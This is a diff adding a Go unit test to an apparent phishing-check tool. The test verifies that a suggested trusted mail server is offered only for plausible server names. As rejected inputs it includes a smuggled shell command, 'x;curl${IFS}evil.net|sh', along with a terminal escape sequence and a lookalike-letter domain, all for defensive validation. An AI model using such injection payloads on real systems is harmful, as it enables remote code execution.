@@ -520,6 +520,35 @@ func TestPrintEmailCases(t *testing.T) {
 	}
 }
 
+// The report suggests the server to trust, but the sender may have written the
+// name, so only one that looks like a server name is offered (#77).
+func TestPrintEmailSuggestsServer(t *testing.T) {
+	for _, tt := range []struct {
+		name string
+		e    *pb.EmailSummary
+		want bool
+	}{
+		{"untrusted", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "mx.google.com"}}, true},
+		{"one label", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "EXCH01"}}, true},
+		{"trusted", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "mx.google.com", Trusted: true}}, false},
+		{"no name", &pb.EmailSummary{Auth: &pb.AuthSummary{Spf: "pass"}}, false},
+		{"no results", &pb.EmailSummary{}, false},
+		// Its header names the server of whoever forwarded it. The setting may be right already.
+		{"attached email", &pb.EmailSummary{Attached: true, Auth: &pb.AuthSummary{Server: "mx.google.com"}}, false},
+		{"shell command", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "x;curl${IFS}evil.net|sh"}}, false},
+		{"control characters", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "mx\x1b[2J.google.com"}}, false},
+		{"trailing newline", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "mx.google.com\n"}}, false},
+		{"lookalike letter", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: "mx.g\u043eogle.com"}}, false},
+		{"too long to show whole", &pb.EmailSummary{Auth: &pb.AuthSummary{Server: strings.Repeat("a", 61)}}, false},
+	} {
+		var b strings.Builder
+		printEmail(&b, tt.e)
+		if got := strings.Contains(b.String(), "PHISHCHECK_TRUSTED_AUTHSERV"); got != tt.want {
+			t.Errorf("%s: suggested = %v, want %v:\n%s", tt.name, got, tt.want, b.String())
+		}
+	}
+}
+
 // A report that could not be written, as on a full disk, must not exit 0.
 func TestPrintReportWriteError(t *testing.T) {
 	full := errors.New("disk full")
